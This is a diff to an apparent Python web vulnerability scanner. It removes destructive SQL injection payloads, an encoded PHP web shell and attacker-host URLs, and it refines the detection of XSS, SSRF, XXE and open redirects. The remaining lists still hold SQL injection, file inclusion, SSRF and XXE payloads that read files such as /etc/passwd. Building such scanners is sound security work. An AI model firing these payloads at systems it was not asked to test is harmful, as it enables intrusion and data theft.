@@ -15,6 +15,7 @@ Tests:
   headers: Security header misconfigurations
 """
 
+import html
 import re
 import urllib.parse
 import json
@@ -26,24 +27,19 @@ from utils.http_client import HTTPClient
 from utils.crawler import Crawler
 
 # Payload Libraries
+
+# These reach a live database, so none of them writes or deletes, and none holds an OR:
+# inside a DELETE or an UPDATE it would match every row of the table.
 SQLI_PAYLOADS = {
     "error_based": [
         "'",
         "''",
         "`",
         "';",
-        "1' OR '1'='1",
-        "1' OR '1'='1'--",
-        "1' OR '1'='1'#",
-        "' OR 1=1--",
-        "' OR 1=1#",
-        "admin'--",
         "1 UNION SELECT NULL--",
         "1 UNION SELECT NULL,NULL--",
         "1 UNION SELECT NULL,NULL,NULL--",
         "' AND 1=CONVERT(int,(SELECT TOP 1 table_name FROM information_schema.tables))--",
-        "'; EXEC xp_cmdshell('whoami')--",
-        "1; DROP TABLE users--",
     ],
     "blind_boolean": [
         "1 AND 1=1",
@@ -54,7 +50,6 @@ SQLI_PAYLOADS = {
     ],
     "time_based": [
         "'; WAITFOR DELAY '0:0:5'--",
-        "' OR SLEEP(5)--",
         "1; SELECT SLEEP(5)--",
         "1 AND (SELECT * FROM (SELECT(SLEEP(5)))a)--",
         "' AND BENCHMARK(5000000,MD5(1))--",
@@ -92,7 +87,6 @@ LFI_PAYLOADS = [
     "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd",
     "php://filter/convert.base64-encode/resource=index.php",
     "php://input",
-    "data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7Pz4=",
     "file:///etc/passwd",
 ]
 
@@ -135,7 +129,7 @@ SSRF_PAYLOADS = [
 XXE_PAYLOADS = [
     '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>',
     '<?xml version="1.0"?><!DOCTYPE data [<!ENTITY file SYSTEM "file:///etc/hosts">]><data>&file;</data>',
-    '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://attacker.com/evil.dtd"> %xxe;]><foo/>',
+    '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://example.invalid/test.dtd"> %xxe;]><foo/>',
 ]
 
 SQLI_ERROR_PATTERNS = [
@@ -166,7 +160,7 @@ LFI_SUCCESS_PATTERNS = [
 RCE_SUCCESS_PATTERNS = [
     r"uid=\d+\(",
     r"root:x:",
-    r"total \d+",
+    r"total \d+\s*(?:<br\s*/?>\s*)?[bcdlps-](?:[r-][w-][xsStT-]){3}",
     r"drwxr",
 ]
 
@@ -369,14 +363,26 @@ class WebVulnScanner:
                 if field.get("type") not in ("submit", "hidden", "file"):
                     self._xss_form(form, field["name"])
 
+    def _mark(self, payload: str, seed: str) -> str:
+        """The payload with a number of its own, so that nothing else on the page can be taken for it."""
+        return payload.replace("alert(1)", f"alert({int(hashlib.md5(seed.encode()).hexdigest()[:6], 16)})")
+
+    def _would_run(self, payload: str, resp) -> bool:
+        """True when a browser would run the payload. A page that encodes it only shows it."""
+        if "html" not in resp.headers.get("Content-Type", "text/html").lower():
+            return False
+        if payload.startswith("javascript:"):  # plain text anywhere but at the start of a link
+            start = r"\b(?:href|src|action|formaction)\s*=\s*[\"']?"
+            return bool(re.search(start + re.escape(payload), resp.text, re.I))
+        return payload in resp.text
+
     def _xss_reflected(self, url: str, param: str):
-        unique = f"vulnscan_{hashlib.md5(url.encode()).hexdigest()[:6]}"
         for payload in XSS_PAYLOADS[:8]:
             try:
-                modified_payload = payload.replace("alert(1)", f"alert('{unique}')")
-                test_url = self._inject_param(url, param, modified_payload)
+                sent = self._mark(payload, url)
+                test_url = self._inject_param(url, param, sent)
                 resp = self.http.get(test_url)
-                if modified_payload in resp.text or unique in resp.text:
+                if self._would_run(sent, resp):
                     self._add_vuln(
                         "Cross-Site Scripting (Reflected)", url, param, payload,
                         f"Payload reflected unencoded in response",
@@ -391,13 +397,12 @@ class WebVulnScanner:
                 continue
 
     def _xss_form(self, form: dict, field_name: str):
-        unique = f"vulnscan_{hashlib.md5(form['action'].encode()).hexdigest()[:6]}"
         for payload in XSS_PAYLOADS[:5]:
             try:
                 data = {inp["name"]: inp.get("value", "test") for inp in form.get("inputs", [])}
-                data[field_name] = payload.replace("alert(1)", f"alert('{unique}')")
+                data[field_name] = sent = self._mark(payload, form["action"])
                 resp = self.http.post(form["action"], data=data)
-                if unique in resp.text:
+                if self._would_run(sent, resp):
                     self._add_vuln(
                         "Cross-Site Scripting (Form)", form["action"], field_name, payload,
                         "XSS payload reflected in response",
@@ -472,7 +477,9 @@ class WebVulnScanner:
                         try:
                             test_url = self._inject_param(url, param, payload)
                             resp = self.http.get(test_url)
-                            if any(indicator in resp.text.lower() for indicator in
+                            # without the address itself, which many pages only repeat
+                            page = urllib.parse.unquote(html.unescape(resp.text)).replace(payload, "").lower()
+                            if any(indicator in page for indicator in
                                    ["ami-id", "instance-id", "computeMetadata", "169.254", "localhost", "root:x:"]):
                                 self._add_vuln(
                                     "Server-Side Request Forgery (SSRF)", url, param, payload,
@@ -496,7 +503,7 @@ class WebVulnScanner:
                         url, data=payload,
                         headers={"Content-Type": "application/xml"}
                     )
-                    if re.search(r"root:.*:0:0:", resp.text) or "127.0.0.1" in resp.text:
+                    if re.search(r"root:.*:0:0:|127\.0\.0\.1\s+localhost", resp.text):
                         self._add_vuln(
                             "XML External Entity Injection (XXE)", url, "xml-body", payload,
                             "External entity content included in response",
@@ -528,10 +535,10 @@ class WebVulnScanner:
     # Open Redirect
     def _test_open_redirect(self):
         redirect_payloads = [
-            "https://evil.com",
-            "//evil.com",
-            "/\\evil.com",
-            "https:evil.com",
+            "https://example.com",
+            "//example.com",
+            "/\\example.com",
+            "https:example.com",
         ]
         for url in self.crawled_urls:
             if "?" not in url:
@@ -545,7 +552,8 @@ class WebVulnScanner:
                             resp = self.http.get(test_url, allow_redirects=False)
                             if resp.status_code in (301, 302, 303, 307, 308):
                                 location = resp.headers.get("Location", "")
-                                if "evil.com" in location:
+                                # after the ? it is only a value handed to a page of the site
+                                if "example.com" in location.split("?")[0]:
                                     self._add_vuln(
                                         "Open Redirect", url, param, payload,
                                         f"Redirect to: {location}",
